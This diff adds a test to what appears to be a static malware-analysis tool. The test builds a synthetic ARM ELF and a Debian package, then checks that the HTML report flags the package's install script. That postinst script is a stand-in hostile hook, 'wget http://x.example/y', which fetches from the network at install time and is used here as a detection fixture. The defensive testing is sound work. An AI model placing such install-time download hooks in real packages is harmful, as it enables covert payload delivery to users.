@@ -188,3 +188,32 @@ def test_deb_sample_through_static_pipeline_and_audit(tmp_path):
     cov = {c["stage"]: c["state"] for c in sm["coverage"]}
     assert cov["structure"] == "present"
     store.close()
+
+
+def test_report_renders_elf_and_deb(tmp_path):
+    import threading
+    from malhound.analysis.static_analysis import run_static_analysis
+    from malhound.db import Store
+    from malhound.jobs import JobContext
+    from malhound.report.report import render_html
+    from malhound.samples import import_sample
+    store = Store(tmp_path / "data")
+    inv = store.create_investigation("r")
+    for name, blob in (("a.elf", make_elf32_arm()),
+                       ("p.deb", make_deb(
+                           [("./control", CONTROL),
+                            ("./postinst", b"wget http://x.example/y")],
+                           [("./t", make_elf32_arm())]))):
+        f = tmp_path / name
+        f.write_bytes(blob)
+        sid = import_sample(store, inv, f)
+        ctx = JobContext(store, store.job_create("static", "sample", sid),
+                         threading.Event())
+        run_static_analysis(store, ctx, sid)
+    dest = tmp_path / "r.html"
+    render_html(store, inv, str(dest))
+    html = dest.read_text()
+    assert "ELF 32-bit little-endian, machine arm" in html
+    assert "Debian package (static inventory)" in html
+    assert "install script; indicators: download" in html
+    store.close()
